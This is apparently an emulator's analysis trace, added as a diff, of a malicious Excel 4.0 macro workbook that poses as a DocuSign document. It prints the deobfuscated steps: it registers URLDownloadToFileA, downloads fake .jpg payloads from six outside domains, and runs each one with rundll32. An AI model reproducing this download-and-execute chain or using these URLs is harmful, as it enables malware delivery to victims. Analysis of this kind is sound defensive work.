@@ -1,0 +1,28 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: 'DocuSign.'!A52
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: 'DocuSign.'!A52
+XLM:A180                                         , FullEvaluation    , GOTO('DocuSign.'!D178)
+XLM:D178                                         , HostAction        , REGISTER(Bob!H39&Bob!H40&Bob!H41&Bob!H42&Bob!H43&Bob!H44,Bob!I39&Bob!I40&Bob!I41&Bob!I42&Bob!I43&Bob!I44&Bob!I45&Bob!I46&Bob!I47&Bob!I48&Bob!I49&"ToFileA","JJCCBB","Kopaters",,1,9)
+XLM:D179                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://abfchurch.org/vdlymuio/3118268.jpg","..\GGrioda.deriiiss5",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://abfchurch.org/vdlymuio/3118268.jpg","..\GGrioda.deriiiss5",0,0) -> 0 [PartialEvaluation]
+XLM:D180                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://rubysales.in/aajfy/3118268.jpg","..\GGrioda.deriiiss1",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://rubysales.in/aajfy/3118268.jpg","..\GGrioda.deriiiss1",0,0) -> 0 [PartialEvaluation]
+XLM:D181                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://unitedstandardslab.com/dosjboay/3118268.jpg","..\GGrioda.deriiiss2",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://unitedstandardslab.com/dosjboay/3118268.jpg","..\GGrioda.deriiiss2",0,0) -> 0 [PartialEvaluation]
+XLM:D182                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://zapovedniydvor.com/rbkkxony/3118268.jpg","..\GGrioda.deriiiss3",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://zapovedniydvor.com/rbkkxony/3118268.jpg","..\GGrioda.deriiiss3",0,0) -> 0 [PartialEvaluation]
+XLM:D183                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://seaviewsholidayresort.co.za/eqtmcs/3118268.jpg","..\GGrioda.deriiiss4",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://seaviewsholidayresort.co.za/eqtmcs/3118268.jpg","..\GGrioda.deriiiss4",0,0) -> 0 [PartialEvaluation]
+XLM:D184                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://abfchurch.org/vdlymuio/3118268.jpg","..\GGrioda.deriiiss5",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://abfchurch.org/vdlymuio/3118268.jpg","..\GGrioda.deriiiss5",0,0) -> 0 [PartialEvaluation]
+XLM:D185                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://aminatech.net/bdzjnurq/3118268.jpg","..\GGrioda.deriiiss6",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://aminatech.net/bdzjnurq/3118268.jpg","..\GGrioda.deriiiss6",0,0) -> 0 [PartialEvaluation]
+XLM:D188                                         , FullEvaluation    , GOTO('DocuSign.'!E178)
+XLM:E178                                         , HostAction        , EXEC("rundll32 ..\GGrioda.deriiiss,DllRegisterServer")
+XLM:E179                                         , HostAction        , EXEC("rundll32 ..\GGrioda.deriiiss1,DllRegisterServer")
+XLM:E180                                         , HostAction        , EXEC("rundll32 ..\GGrioda.deriiiss2,DllRegisterServer")
+XLM:E181                                         , HostAction        , EXEC("rundll32 ..\GGrioda.deriiiss3,DllRegisterServer")
+XLM:E182                                         , HostAction        , EXEC("rundll32 ..\GGrioda.deriiiss4,DllRegisterServer")
+XLM:E183                                         , HostAction        , EXEC("rundll32 ..\GGrioda.deriiiss5,DllRegisterServer")
+XLM:E184                                         , HostAction        , EXEC("rundll32 ..\GGrioda.deriiiss6,DllRegisterServer")
+XLM:E186                                         , End               , HALT()
